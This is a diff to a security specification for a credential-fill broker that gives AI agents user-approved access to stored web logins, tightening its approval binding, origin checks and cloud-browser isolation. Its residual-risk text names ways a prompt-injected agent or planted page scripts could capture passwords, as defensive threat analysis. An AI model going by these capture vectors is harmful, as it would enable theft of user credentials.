@@ -53,7 +53,9 @@ The MCP layer **MUST** pass an authenticated caller identity (`agent_id` and age
 
 ### 3.1 `list_logins` Request Schema
 
-Returns non-secret metadata for logins the calling agent is permitted to see, optionally filtered by `origin`, `query`, or `tag`.
+Returns non-secret metadata for eligible web logins the calling agent is permitted to see, optionally filtered by `origin`, `query`, or `tag`. Items are excluded when `deleted == true`, `agent_access.enabled == false`, the calling `agent_id` is in `deny_agents`, `allow_agents` is non-empty and the calling `agent_id` is not in it, or `origins` is empty (non-web entries cannot be filled over HTTPS).
+
+Origin regex patterns in Sections 3.1–3.4 are syntactic pre-filters only; the WHATWG URL parsing and canonicalization rules in Section 4 are normative. The canonical `tags` rule across this specification and `docs/specs/vault-format-v1.md` is at most 16 items, each 1–32 characters matching `^[a-z0-9][a-z0-9._-]*$`.
 
 ```json
 {
@@ -78,7 +80,7 @@ Returns non-secret metadata for logins the calling agent is permitted to see, op
     "tag": {
       "type": "string",
       "minLength": 1,
-      "maxLength": 64,
+      "maxLength": 32,
       "pattern": "^[a-z0-9][a-z0-9._-]*$",
       "description": "Optional exact tag filter."
     }
@@ -88,7 +90,9 @@ Returns non-secret metadata for logins the calling agent is permitted to see, op
 
 ### 3.2 `list_logins` Success Response Schema
 
-The metadata allowlist per login item is **exactly** `(id, label, origins, account_identifier, tags, agent_access_enabled)`. No password, OTP seed, recovery code, note, custom field, revision metadata, or ciphertext field may appear.
+Only eligible web logins are returned under strict least-privilege visibility: the broker **MUST** exclude any vault item where `deleted == true`, `agent_access.enabled == false`, the calling `agent_id` is in `deny_agents`, `allow_agents` is non-empty and the calling `agent_id` is not in it, or `origins` is empty (non-web entries cannot be filled over HTTPS, preserving `origins` `minItems: 1`).
+
+The metadata allowlist per login item is **exactly** `(id, label, origins, account_identifier, tags)`. No password, OTP seed, recovery code, note, custom field, revision metadata, or ciphertext field may appear. Returned entries in `logins` **MUST** be sorted deterministically by `id` (`login_id`) ascending so capping at `maxItems: 500` is stable. When more eligible logins exist than returned, `truncated` **MUST** be `true` (cursor pagination is deferred as a future extension, not v1).
 
 ```json
 {
@@ -97,8 +101,12 @@ The metadata allowlist per login item is **exactly** `(id, label, origins, accou
   "title": "list_logins Success Response",
   "type": "object",
   "additionalProperties": false,
-  "required": ["logins"],
+  "required": ["logins", "truncated"],
   "properties": {
+    "truncated": {
+      "type": "boolean",
+      "description": "True when more eligible logins exist than the returned items (capped at maxItems: 500)."
+    },
     "logins": {
       "type": "array",
       "maxItems": 500,
@@ -110,8 +118,7 @@ The metadata allowlist per login item is **exactly** `(id, label, origins, accou
           "label",
           "origins",
           "account_identifier",
-          "tags",
-          "agent_access_enabled"
+          "tags"
         ],
         "properties": {
           "id": {
@@ -133,7 +140,7 @@ The metadata allowlist per login item is **exactly** `(id, label, origins, accou
             "items": {
               "type": "string",
               "maxLength": 2048,
-              "pattern": "^https://[^\\s/@?#]+(?::[0-9]{1,5})?$"
+              "pattern": "^https://[^\\s/@?#\\\\]+(?::[0-9]{1,5})?$"
             },
             "description": "Exact HTTPS origins allowed for fill."
           },
@@ -144,18 +151,14 @@ The metadata allowlist per login item is **exactly** `(id, label, origins, accou
           },
           "tags": {
             "type": "array",
-            "maxItems": 32,
+            "maxItems": 16,
             "uniqueItems": true,
             "items": {
               "type": "string",
               "minLength": 1,
-              "maxLength": 64,
+              "maxLength": 32,
               "pattern": "^[a-z0-9][a-z0-9._-]*$"
             }
-          },
-          "agent_access_enabled": {
-            "type": "boolean",
-            "description": "Whether this login may be requested for fills by agents."
           }
         }
       }
@@ -248,7 +251,7 @@ Result-only response. `filled_origin` contains strictly `scheme://host[:port]` (
         "filled_origin": {
           "type": "string",
           "maxLength": 2048,
-          "pattern": "^https://[^\\s/@?#]+(?::[0-9]{1,5})?$"
+          "pattern": "^https://[^\\s/@?#\\\\]+(?::[0-9]{1,5})?$"
         },
         "error_code": {
           "type": "null"
@@ -278,7 +281,6 @@ Result-only response. `filled_origin` contains strictly `scheme://host[:port]` (
             "agent_revoked",
             "agent_not_registered",
             "login_not_found",
-            "agent_access_disabled",
             "origin_not_allowed",
             "origin_mismatch",
             "approval_denied",
@@ -328,7 +330,6 @@ When `status` is `"denied"` or `"failed"`, `error_code` **MUST** equal `error.co
         "agent_revoked",
         "agent_not_registered",
         "login_not_found",
-        "agent_access_disabled",
         "origin_not_allowed",
         "origin_mismatch",
         "approval_denied",
@@ -384,20 +385,19 @@ When `status` is `"denied"` or `"failed"`, `error_code` **MUST** equal `error.co
 | `vault_locked` | `"Vault is locked; user unlock is required."` | No active unlocked session key in broker memory. | Vault is unavailable until the user unlocks it. | Yes, after user unlocks. |
 | `agent_revoked` | `"Calling agent has been revoked."` | Registered `agent_id` is marked revoked. | This agent cannot access VaultMCP. | No. |
 | `agent_not_registered` | `"Calling agent is not registered."` | MCP session identity is unknown to broker. | Agent lacks enrollment. | No. |
-| `login_not_found` | `"Requested login was not found."` | `login_id` does not exist or is hidden from this agent. | No usable login matches `login_id`. | No (call `list_logins`). |
-| `agent_access_disabled` | `"Agent access is disabled for this login."` | Login exists and is visible in `list_logins`, but `agent_access_enabled` is `false`. | Login cannot be filled by agents (same fact as `list_logins`). | No. |
-| `origin_not_allowed` | `"Target URL origin is not allowed for this login."` | Pre-approval check: normalized origin of `target_url` is not in login's exact `origins` allowlist, or scheme is not `https`. | Target URL is rejected; no approval prompt shown. | Only with an allowed login/origin. |
-| `origin_mismatch` | `"Browser origin did not match the approved origin."` | Injection-time check: browser top-level origin, frame ancestor origin, or form `action` origin differs from the approved `exact_origin`. | Navigation, redirect, or cross-origin form blocked the fill. | Only after user is on the legitimate page. |
+| `login_not_found` | `"Requested login was not found."` | `login_id` does not exist, is tombstoned, has `agent_access.enabled == false`, is denied to this agent (`deny_agents` or excluded by non-empty `allow_agents`), or is non-web (`origins` empty). | No usable login matches `login_id`. | No (call `list_logins`). |
+| `origin_not_allowed` | `"Target URL origin is not allowed for this login."` | Pre-approval check (or live re-check at approval completion / `PASSWORD_STEP`): normalized origin of `target_url` (or bound `exact_origin`) is not in login's exact `origins` allowlist, or scheme is not `https`. | Target URL is rejected; no approval prompt shown or pending approval aborted. | Only with an allowed login/origin. |
+| `origin_mismatch` | `"Browser origin did not match the approved origin."` | Injection-time check: browser top-level origin, frame ancestor origin, `document.baseURI` origin, or resolved form owner `action` / associated submit control `formaction` origin (including detached `form="<id>"` controls, or nonexistent/ambiguous `form` ID) differs from the approved `exact_origin`. | Navigation, redirect, or cross-origin form blocked the fill. | Only after user is on the legitimate page. |
 | `approval_denied` | `"User denied the credential fill request."` | User explicitly clicked Deny (`status: "denied"`). | Request was declined; cooldown starts. | No immediate retry (respect cooldown). |
 | `approval_timeout` | `"Approval request expired before a decision was made."` | 60-second approval TTL elapsed without decision (`status: "denied"`). | Prompt expired with no approval. | Yes, only if still needed and user is available. |
-| `approval_invalid` | `"Approval binding could not be verified."` | HMAC mismatch, expired/replayed nonce, or `browser_session_id` change at injection. | Broker aborted without decrypting or filling. | Yes, as a fresh request if state changed legitimately. |
+| `approval_invalid` | `"Approval binding could not be verified."` | HMAC mismatch, expired/replayed nonce, or `browser_session_id` / `isolation_mode` / binding-tuple change at injection. | Broker aborted without decrypting or filling. | Yes, as a fresh request if state changed legitimately. |
 | `browser_unavailable` | `"Target browser session is unavailable."` | No active browser tab/session reachable over the broker control channel. | Browser is closed or unreachable. | Yes, once browser is ready. |
-| `capability_check_failed` | `"Cloud browser failed required isolation checks."` | Cloud provider capability handshake failed, expired, or omitted a required control/isolation property. | Cloud fill refused (fail closed); no silent downgrade. | No, until provider configuration is fixed. |
+| `capability_check_failed` | `"Cloud browser failed required isolation checks."` | Cloud provider capability handshake failed, signing key was unpinned/invalid, descriptor or exclusive fill lock expired or mismatched its bound digest/`isolation_mode`, or `agent_channels_suspended` was not `true` in either cloud isolation mode. | Cloud fill refused (fail closed); no silent downgrade. | No, until provider configuration is fixed. |
 | `form_not_found` | `"Sign-in form could not be identified on the page."` | No eligible visible identifier or password input found (including closed shadow DOM). | Page structure is unsupported or not a login page. | No immediate retry; hand off to user. |
 | `ambiguous_form` | `"Multiple candidate sign-in fields were detected."` | More than one eligible password field (or ambiguous competing forms) found. | Broker refused to guess which field to fill. | No; hand off to user. |
 | `challenge_required` | `"User verification challenge encountered; manual action required."` | CAPTCHA, WebAuthn, SMS/TOTP, or push 2FA detected during sign-in. | Automated flow aborted; user must complete challenge. | No; wait for user. |
 | `step_timeout` | `"Sign-in step exceeded its allowed timeout."` | A multi-step transition or page load did not complete within its step limit. | Flow timed out without revealing entered values. | Yes, once network/site stabilizes. |
-| `fill_failed` | `"Credential injection failed."` | DOM write or browser event dispatch failed after passing checks. | Fill did not succeed; buffers zeroized. | Optional single retry after user check. |
+| `fill_failed` | `"Credential injection failed."` | DOM write, browser event dispatch, or pre-write `input.type === "password"` re-check failed after passing origin checks. | Fill did not succeed; buffers zeroized. | Optional single retry after user check. |
 | `submit_failed` | `"Form submission failed after injection."` | Submit trigger failed or post-submit state could not be confirmed; password field cleared where possible. | Credentials may have been entered; do not blindly resubmit. | No; ask user to verify. |
 | `rate_limited` | `"Request rate limit or approval cooldown active."` | Per-agent limit, denial cooldown, or pending-approval cap exceeded. | Caller must wait `retry_after_seconds`. | Yes, after backoff. |
 | `invalid_request` | `"Request did not conform to the tool schema."` | Schema validation failed (extra properties, bad scheme, cloud `fill_only`, oversized string). | Client sent malformed arguments. | Only after fixing arguments. |
@@ -444,7 +444,7 @@ Before any credential decryption occurs, the broker **MUST** render the followin
 The broker binds each approval decision to the exact execution context so neither an agent nor a racing page can swap parameters between approval and injection:
 
 1. At broker startup (or vault unlock), the broker generates a 256-bit ephemeral secret key `K_approval` from an OS CSPRNG, held strictly in broker memory and wiped on vault lock or process exit.
-2. After pre-approval origin validation and browser session resolution, the broker constructs a pending-approval record containing:
+2. After pre-approval origin validation and browser session resolution, the broker constructs an immutable pending-approval snapshot containing:
    - `version`: `"1"`
    - `request_id`: 128-bit CSPRNG UUIDv4 generated by the broker (never agent-supplied)
    - `approval_nonce`: 256-bit CSPRNG random bytes
@@ -453,32 +453,39 @@ The broker binds each approval decision to the exact execution context so neithe
    - `exact_origin`: canonical `scheme://host[:port]`
    - `browser_session_id`: opaque session identifier obtained directly from the broker-to-browser control channel
    - `browser_target`: `local_browser` or `cloud_browser`
+   - `isolation_mode`: `"local_cdp_bidi" | "pre_handoff_isolated" | "atomic_fill_and_submit"`
    - `submit_mode`: resolved effective mode
+   - `capability_descriptor_sha256`: SHA-256 hex digest of the canonical signed capability descriptor for `cloud_browser` (`null` for `local_browser`)
+   - `lock_token_sha256`: SHA-256 hex digest of the active exclusive fill-lock token for `cloud_browser` when acquired pre-prompt (`null` for `local_browser`, or when post-approval lock acquisition is used per Section 7.2)
    - `issued_at`, `expires_at`: monotonic + UTC epoch timestamps (`expires_at - issued_at <= 60s`)
-3. When the user clicks **Approve**, the broker computes:
+3. At **prompt creation** (before rendering the UI, not lazily on click), the broker freezes the displayed snapshot and computes:
    ```text
    binding_payload = canonical_json({
      version, request_id, approval_nonce, agent_id, login_id,
-     exact_origin, browser_session_id, browser_target, submit_mode,
+     exact_origin, browser_session_id, browser_target, isolation_mode,
+     submit_mode, capability_descriptor_sha256, lock_token_sha256,
      issued_at, expires_at
    })
    approval_mac = HMAC-SHA256(K_approval, "VaultMCP-Approval-v1\x00" || binding_payload)
    ```
-   (Length-prefixed or RFC 8785 JCS canonicalization **MUST** be used to prevent field-boundary ambiguity.)
-4. Immediately before decryption and again immediately before DOM injection, the broker:
-   - Re-reads `exact_origin` and `browser_session_id` directly from the browser control channel.
+   Computing `approval_mac` over the immutable displayed snapshot ensures async mutation of the pending record cannot be signed silently when the user clicks **Approve**. (Length-prefixed or RFC 8785 JCS canonicalization **MUST** be used to prevent field-boundary ambiguity.)
+4. Upon user **Approve**, immediately before decryption, and again immediately before DOM injection, the broker:
+   - Re-verifies live authorization state: (a) the vault is still unlocked (`vault_locked` otherwise); (b) `agent_id` is not revoked in the local kill-switch store or `agents[]` (`agent_revoked` otherwise); (c) `login_id` still exists and is not tombstoned (`login_not_found` otherwise); (d) `item.agent_access` still evaluates to `ELIGIBLE` for `agent_id` per `docs/specs/vault-format-v1.md` §5.4 (`login_not_found` otherwise, matching the collapsed error contract in Section 3.6); and (e) `exact_origin` is still present in `item.origins` (`origin_not_allowed` otherwise).
+   - Re-reads `exact_origin`, `browser_session_id`, and `isolation_mode` directly from the browser control channel (and for `cloud_browser`, re-verifies `capability_descriptor_sha256`, `lock_token_sha256`, and live exclusive-lock liveness/unexpired lease per Section 7.2).
    - Recomputes `expected_mac` using the live values and compares with `approval_mac` in constant time.
    - Checks `now <= expires_at` using a monotonic clock.
-   - Atomically removes `approval_nonce` from the in-memory pending table (compare-and-delete under mutex) and inserts a digest of it into a bounded replay cache until `expires_at`.
-5. If any check fails, the approval is invalidated, **no decryption** (or immediate zeroization if already on a later step) occurs, and the broker returns `origin_mismatch` (for origin drift) or `approval_invalid` (for nonce/session/MAC/expiry failure).
+   - Atomically removes `approval_nonce` from the in-memory pending table (compare-and-delete under mutex) on consumption and inserts a digest of it into a bounded replay cache until `expires_at`. Replay prevention relies on atomic compare-and-delete from the pending table; eviction from the bounded replay cache does not reopen replay.
+5. If any check fails, the approval is invalidated, **no decryption** (or immediate zeroization if already on a later step) occurs, and the broker returns `vault_locked`, `agent_revoked`, `login_not_found`, or `origin_not_allowed` (for live authorization failures), `origin_mismatch` (for origin drift), `capability_check_failed` (for cloud `isolation_mode`, `capability_descriptor_sha256`, `lock_token_sha256`, or lock-liveness failure), or `approval_invalid` (for nonce/session/MAC/expiry failure).
+6. **In-flight cancellation:** Any agent revocation, login revocation/deletion, `origins` removal, or vault lock event **MUST** immediately cancel all matching pending-approval records, dismiss their UI prompts, wipe any pending transient state, and terminate in-flight multi-step flows before `PASSWORD_STEP` decryption.
 
 ### 5.4 Decryption Timing
 
 The vault entry's secret payload **MUST NOT** be decrypted until:
 1. Pre-approval origin validation passed.
-2. User approval succeeded and `approval_mac` verified.
-3. For single-step forms: the browser origin, frame chain, form `action`, and target input fields are verified.
+2. User approval succeeded and `approval_mac` verified (including `isolation_mode`, and for `cloud_browser`, `capability_descriptor_sha256`, `lock_token_sha256`, and active lock liveness).
+3. For single-step forms: the browser origin, frame chain, form owner/`action`, and target input fields are verified.
 4. For multi-step forms: the `PASSWORD_STEP` state is actually reached (Section 8).
+5. Live vault-unlocked, agent-active, login-eligible, and `exact_origin ∈ item.origins` checks passed immediately before decryption.
 
 ## 6. TOCTOU Prevention and Fill-Time Security Guardrails
 
@@ -486,11 +493,11 @@ Between approval display and DOM write, the page may navigate, redirect, swap fr
 
 1. **Authoritative origin read:** Query the browser control channel directly for the active top-level frame's security origin (`frameTree.frame.securityOrigin` / `window.location.origin` via trusted CDP/BiDi channel). Never trust agent-supplied URLs or cached pre-approval state.
 2. **Mid-approval navigation/redirect:** If the live origin differs from `exact_origin`, abort with `origin_mismatch`.
-3. **Form `action` origin validation:** Resolve the enclosing `<form>` element's `action` attribute (and the submit control's `formaction`, if present) against `document.baseURI` using WHATWG URL parsing. An empty `action` resolves to the document URL. Verify that `document.baseURI` itself has origin `exact_origin` (guarding against `<base href>` hijacks) and that the resolved submission URL has origin equal to `exact_origin`. Otherwise abort with `origin_mismatch`.
+3. **Form `action` origin validation:** Resolve the input's **associated form owner** via the HTML form-association algorithm (`input.form`, honoring the `form="..."` attribute even when detached or nested inside a different `<form>`). Check the associated form's `action` attribute **and every associated submit control's** `formaction` (including external controls referencing that form via `form="<id>"`) against `document.baseURI` using WHATWG URL parsing. An empty `action` resolves to the document URL. Verify that `document.baseURI` itself has origin `exact_origin` (guarding against `<base href>` hijacks) and that every resolved submission URL has origin equal to `exact_origin`. If a password input has `form="..."` pointing to a nonexistent or ambiguous form ID, or if any candidate submit control's resolved `formaction` leaves `exact_origin`, abort with `origin_mismatch`.
 4. **No cross-origin iframes:** Candidate inputs **MUST** reside in the top-level document, or in a nested frame where **every** ancestor frame up to the root has exact origin `exact_origin`. Any cross-origin frame in the chain causes abort with `origin_mismatch`.
 5. **No HTTP downgrade:** Re-verify `https` scheme on both document origin and resolved form `action` origin.
 6. **Subdomain confusion:** Exact tuple match only (Section 4). A redirect from `https://portal.example.com` to `https://login.portal.example.com` fails unless `https://login.portal.example.com` is in the login's allowlist **and** was the approved origin.
-7. **Post-check injection window:** Re-check `exact_origin` immediately before assigning the password value and (if submitting) immediately before triggering submit.
+7. **Post-check injection window:** Immediately before assigning the password value (and again before triggering submit), atomically re-verify: `exact_origin`, HTTPS scheme, full ancestor frame chain, `document.baseURI` origin, resolved form `action` / associated submit controls' `formaction` origin, and `input.type === "password"` (abort with `fill_failed` if unmasked or replaced, or `origin_mismatch` if origin/frame/form-action drifted).
 
 ## 7. Delivery Topologies (No Browser Extension)
 
@@ -507,7 +514,8 @@ In Topology A, the VaultMCP broker connects directly to the user's local browser
   - The debugging port, socket path, and bearer token **MUST NOT** appear in agent prompts, tool responses, logs, or agent environment variables.
   - OS-level process/user or container isolation separates the agent process from the broker and browser debugging socket. *(Residual risk: if a user runs an unconstrained agent directly as the same OS user with full filesystem/process access on the host, the agent could bypass MCP boundaries at the OS layer — documented in `docs/security/threat-model.md`.)*
 - **Safe injection mechanics:**
-  - Pass credential values as bound JSON parameters to an ephemeral function invocation (e.g., CDP `Runtime.callFunctionOn` with `arguments`), **never** interpolated into JavaScript source strings.
+  - Execute discovery and injection scripts inside an **isolated world / sandbox realm** (e.g., CDP `Page.createIsolatedWorld` or WebDriver BiDi sandbox realm) so page-modified JS globals/prototypes (such as `Object.getOwnPropertyDescriptor`, the `HTMLInputElement.prototype` value setter, or `EventTarget.prototype.dispatchEvent`) cannot hook the native setter invocation. *(Note: DOM event listeners for `input`/`change`/`submit` registered by page JavaScript on the target node remain an inherent browser-level surface once a credential enters a web page.)*
+  - Pass credential values as bound JSON parameters to an ephemeral function invocation (e.g., CDP `Runtime.callFunctionOn` with `arguments` inside the isolated world), **never** interpolated into JavaScript source strings.
   - Set the input value via the native property setter (`HTMLInputElement.prototype` value setter) and dispatch standard `input` and `change` events. Suppress exception message echoing back to the MCP layer.
   - Disable console/stack/protocol payload logging inside the broker's CDP/BiDi client.
   - After fill (and optional submit), zeroize broker buffers and clear any transient JS parameter references.
@@ -522,23 +530,26 @@ sequenceDiagram
 
     Agent->>MCP: request_fill(login_id, target_url, "local_browser", intent_summary)
     MCP->>Broker: Forward request + authenticated agent_id
-    Broker->>Broker: Check vault unlocked, agent active, rate limits
+    Broker->>Broker: Check vault unlocked, agent active, login eligible, rate limits
     Broker->>Broker: Normalize target_url & exact-match login origins
     alt Origin invalid or HTTP
         Broker-->>MCP: error(origin_not_allowed)
         MCP-->>Agent: Fixed-template error
     end
     Broker->>Browser: Authenticated CDP/BiDi: read session_id + top-level origin
+    Broker->>Broker: Freeze displayed snapshot & compute approval_mac (HMAC-SHA256)
     Broker->>UI: Show agent, highlighted origin, label/acct, untrusted intent, 60s TTL
-    UI-->>Broker: User Approve (binds HMAC over tuple + single-use nonce)
-    Broker->>Browser: Re-read session_id, origin, frame chain, form action
-    alt Origin/session/HMAC/nonce mismatch
-        Broker-->>MCP: error(origin_mismatch or approval_invalid)
+    Note over Broker,UI: Revocation, origins removal, or vault lock cancels prompt immediately
+    UI-->>Broker: User Approve (immutable snapshot + single-use nonce)
+    Broker->>Broker: Re-check vault unlocked, agent active, login eligible, origin in item.origins
+    Broker->>Browser: Re-read session_id, origin, baseURI, frame chain, form owner/action, input.type
+    alt Live auth, origin, session, HMAC, or nonce failure
+        Broker-->>MCP: error(vault_locked / agent_revoked / login_not_found / origin_not_allowed / origin_mismatch / approval_invalid)
         MCP-->>Agent: Fixed-template error
     end
-    Broker->>Broker: Discover inputs (multi-step state machine if needed)
-    Broker->>Broker: Decrypt password only at password step
-    Broker->>Browser: Inject via parameterized CDP/BiDi call (+ optional submit)
+    Broker->>Broker: Discover inputs in isolated world (multi-step state machine if needed)
+    Broker->>Broker: Re-check live auth & origin; decrypt password only at PASSWORD_STEP
+    Broker->>Browser: Re-verify pre-write guards; inject in isolated world (+ optional submit)
     Broker->>Broker: Zeroize buffers & write secret-free audit log
     Broker-->>MCP: result(status="filled", request_id, filled_origin)
     MCP-->>Agent: result(status="filled", request_id, filled_origin, error_code=null)
@@ -557,7 +568,7 @@ Cloud browsers present a higher risk than local browsers because the agent often
 2. **Atomic fill-and-submit with origin pinning (fallback):**
    - When true pre-handoff isolation is unavailable during an already-active session, the broker executes a single provider-side atomic operation: pin `exact_origin`, fill identifier + password, trigger submit, wait up to the post-submit settle timeout for navigation / password-field removal, and overwrite the password field value with `""` in a `finally` block if navigation stalls.
    - `submit_mode` **MUST** be `atomic_fill_and_submit` for `cloud_browser` in v1.
-   - **Residual risk statement:** In atomic fallback mode, if the cloud environment permits concurrent agent JS execution, CDP/BiDi attachment, screenshot/video streaming, DOM snapshots, or network/HAR capture during the fill window, a compromised or prompt-injected agent could potentially observe the keystrokes, DOM value, or submitted HTTP POST body. This risk is explicitly accepted only when the user approves a prompt visibly marked as `cloud_browser (atomic fallback)`.
+   - **Residual risk statement:** In atomic fallback mode, if the cloud environment permits concurrent agent JS execution, CDP/BiDi attachment, screenshot/video streaming, DOM snapshots, or network/HAR capture during the fill window, a compromised or prompt-injected agent could potentially observe the keystrokes, DOM value, or submitted HTTP POST body. Even when agent control channels are suspended during the fill window, pre-planted page scripts (`MutationObserver`, `input`/`submit` listeners, or monkey-patched `fetch`/`XMLHttpRequest`/`FormData`) installed earlier in an active agent session can persist and capture submitted credentials. Prefer `pre_handoff_isolated` on a fresh detached context wherever supported. Atomic fallback is accepted only when the user approves a prompt visibly marked as `cloud_browser (atomic fallback)`; if agent channels cannot be suspended, the fill MUST be refused (`capability_check_failed`).
 
 #### Deployment Assumptions (Requirements to Verify With Providers)
 
@@ -568,7 +579,7 @@ Cloud browsers present a higher risk than local browsers because the agent often
 | **Broker MUST receive** | TLS-authenticated (preferably mTLS) broker-only control endpoint with short-lived scoped credentials. | Both |
 | **Broker MUST receive** | Authoritative attestation of `browser_session_id`, top-level `securityOrigin`, and frame ancestry from the control plane. | Both |
 | **Broker MUST receive** | Execution channel that disables request/argument/payload logging, crash-dump argument capture, and session-replay recording for broker calls. | Both |
-| **Broker MUST receive** | Exclusive fill lock that suspends all agent control handles for the duration of the fill/submit cycle (with lock acknowledgement token). | Pre-handoff (preferred) |
+| **Broker MUST receive** | Exclusive fill lock that suspends all agent control handles for the duration of the fill/submit cycle (with bounded expiry and lock acknowledgement token). | Both (required in pre-handoff and atomic fallback alike; no unsuspended override) |
 | **Broker MUST receive** | Server-side atomic primitive pinning origin + fill + submit + DOM wipe on failure. | Atomic fallback |
 | **Agent MUST NOT have during fill** | CDP / WebDriver BiDi attach, target inspection, or protocol event streams. | Both (enforced by provider) |
 | **Agent MUST NOT have during fill** | JavaScript evaluation, injected preload scripts, or console output access. | Both |
@@ -581,13 +592,16 @@ Cloud browsers present a higher risk than local browsers because the agent often
 Before displaying approval for any `cloud_browser` fill, the broker **MUST** perform a capability handshake over TLS against the provider control endpoint:
 
 1. Broker sends a fresh random `challenge_nonce` and requested `browser_session_id` to the provider's capability endpoint.
-2. Provider returns a signed capability descriptor (verified against pinned provider keys) listing: `session_id`, `challenge_nonce`, `isolation_mode` (`pre_handoff_isolated` | `atomic_fill_and_submit`), `agent_channels_suspended` (boolean), `payload_logging_disabled` (boolean), `origin_pinning_supported` (boolean), and `expires_at`.
+2. Provider returns a signed capability descriptor signed with **Ed25519** (or an explicitly configured asymmetric signature algorithm) and tagged with `key_id`, listing: `session_id`, `challenge_nonce`, `isolation_mode` (`pre_handoff_isolated` | `atomic_fill_and_submit`), `agent_channels_suspended` (boolean), `payload_logging_disabled` (boolean), `origin_pinning_supported` (boolean), and `expires_at`.
+   - **Key pinning and rotation:** Signature verification **MUST** use out-of-band pinned provider verification keys — unpinned trust-on-first-use (TOFU) signing keys **MUST** be rejected. Key rotation uses an overlapping pinned key set keyed by `key_id` with explicit validity/expiration timestamps and revocation of retired keys; any unknown, expired, or revoked `key_id` fails closed with `capability_check_failed`.
 3. Broker verifies:
-   - Signature valid, `challenge_nonce` matches, `session_id` matches, and descriptor is unexpired.
+   - Signature valid under a pinned key, `challenge_nonce` matches, `session_id` matches, and descriptor is unexpired.
    - `payload_logging_disabled === true` and `origin_pinning_supported === true`.
-   - For `pre_handoff_isolated`, `agent_channels_suspended === true`.
-   - For `atomic_fill_and_submit` fallback, the user's explicit policy allows atomic fallback **and** the approval UI prominently labels the residual-risk mode.
-4. **Fail closed:** If any check fails, times out, returns an unknown schema, or indicates downgrade/missing isolation, the broker **MUST** refuse the cloud fill with `capability_check_failed` and **MUST NOT** degrade silently to an unisolated session.
+   - `agent_channels_suspended === true` for `pre_handoff_isolated`.
+   - For `atomic_fill_and_submit` fallback: the user's explicit policy allows atomic fallback, the approval UI prominently labels the residual-risk mode, **and** `agent_channels_suspended === true` during the atomic fill window. There is no unsuspended override: if agent channels cannot be suspended, the broker MUST refuse the fill with `capability_check_failed`.
+   - The broker computes `capability_descriptor_sha256` (SHA-256 of the canonical signed descriptor) and binds it together with `isolation_mode` into the approval `binding_payload` (Section 5.3).
+4. **Exclusive fill lock and liveness:** The broker **SHOULD** prefer acquiring the exclusive fill lock *after* user approval where the provider supports post-approval lock acquisition (so idle 60-second prompts cannot stall active cloud sessions). In that case, `lock_token_sha256` is `null` in the pre-approval binding and the post-approval lock acknowledgement **MUST** bind to the same `request_id`, `session_id`, and `isolation_mode`. When a lock is acquired before approval display, its `lock_token_sha256` is included in `binding_payload` and `approval_mac`. In **both** designs, the broker **MUST** re-verify lock liveness, unexpired lease, matching `lock_token_sha256`, `isolation_mode`, and `capability_descriptor_sha256` immediately before decryption and injection; expired, lost, or mismatched locks fail closed with `capability_check_failed`.
+5. **Fail closed:** If any check fails, times out, returns an unknown schema, or indicates downgrade/missing isolation, the broker **MUST** refuse the cloud fill with `capability_check_failed` and **MUST NOT** degrade silently to an unisolated session.
 
 ```mermaid
 sequenceDiagram
@@ -599,21 +613,25 @@ sequenceDiagram
 
     Agent->>MCP: request_fill(login_id, target_url, "cloud_browser", intent_summary)
     MCP->>Broker: Forward request + authenticated agent_id
-    Broker->>Broker: Validate vault, agent, rate limits, exact origin
+    Broker->>Broker: Validate vault, agent, login eligible, rate limits, exact origin
     Broker->>Cloud: mTLS capability handshake (challenge_nonce, session_id)
-    Cloud-->>Broker: Signed capability descriptor
-    alt Handshake fails or isolation missing
+    Cloud-->>Broker: Ed25519-signed capability descriptor (key_id, isolation_mode, expires_at)
+    alt Signature unpinned/invalid, handshake fails, or required isolation missing
         Broker-->>MCP: error(capability_check_failed)
         MCP-->>Agent: Fixed-template error
     end
-    Broker->>Cloud: Request exclusive fill lock (suspend agent channels)
-    Cloud-->>Broker: Lock ack (origin, frame chain, session_id)
-    Broker->>UI: Show agent, highlighted origin, label/acct, cloud mode, untrusted intent, 60s TTL
-    UI-->>Broker: User Approve (HMAC binding + single-use nonce)
-    Broker->>Cloud: Verify binding, origin, form action; run multi-step state machine
-    Note over Broker,Cloud: Agent has no CDP, JS, screenshot, DOM, or network access during fill
-    Broker->>Broker: Decrypt password only at password step
-    Broker->>Cloud: Atomic inject + submit (no payload logging)
+    Broker->>Broker: Check agent_channels_suspended === true (both cloud modes, no override)
+    Broker->>Broker: Freeze snapshot & compute approval_mac (binds isolation_mode + capability_descriptor_sha256)
+    Broker->>UI: Show agent, highlighted origin, label/acct, cloud mode/risk banner, untrusted intent, 60s TTL
+    Note over Broker,UI: Revocation, origins removal, or vault lock cancels prompt immediately
+    UI-->>Broker: User Approve (immutable snapshot + single-use nonce)
+    Broker->>Cloud: Acquire exclusive fill lock post-approval (or verify pre-acquired lock_token_sha256)
+    Cloud-->>Broker: Lock ack (lock_token, expires_at, session_id, isolation_mode, origin, frame chain)
+    Broker->>Broker: Re-verify live auth, MAC, isolation_mode, capability digest & lock liveness/expiry
+    Broker->>Cloud: Re-verify origin, baseURI, frame chain, form owner/action, input.type
+    Note over Broker,Cloud: Agent has no CDP, JS, screenshot, DOM, or network access during fill (pre-planted script risk noted)
+    Broker->>Broker: Re-check live auth & lock liveness; decrypt password only at PASSWORD_STEP
+    Broker->>Cloud: Atomic inject in isolated world + submit (no payload logging)
     Cloud-->>Broker: Navigation complete & password input absent (or cleared)
     Broker->>Broker: Zeroize buffers & write secret-free audit log
     Broker->>Cloud: Purge sign-in network log & release lock to agent
@@ -656,11 +674,11 @@ stateDiagram-v2
 | --- | --- | --- |
 | `IDENTIFIER_STEP` | Visible `autocomplete="username"` or `autocomplete="email"` (or unambiguous text/email input paired with a Next/Continue submit button) and **no** visible password input. | **No** (uses metadata `account_identifier`). |
 | `ACCOUNT_SELECTION_STEP` | List/grid of selectable account items where exactly one entry matches `account_identifier`. If zero or multiple match, abort with `ambiguous_form`. | **No**. |
-| `PASSWORD_STEP` | Exactly one eligible visible `autocomplete="current-password"` or `input[type="password"]` (Section 9). If an identifier input is also present and empty on a single-step form, fill `account_identifier` first. | **Yes — only now**, after re-verifying origin, frames, and form `action`. |
+| `PASSWORD_STEP` | Exactly one eligible visible `autocomplete="current-password"` or `input[type="password"]` (Section 9). If an identifier input is also present and empty on a single-step form, fill `account_identifier` first. | **Yes — only now**, after re-verifying live vault-lock, agent/login revocation, `exact_origin ∈ item.origins`, frames, form owner/`action`, and (for cloud) lock liveness and binding digests. |
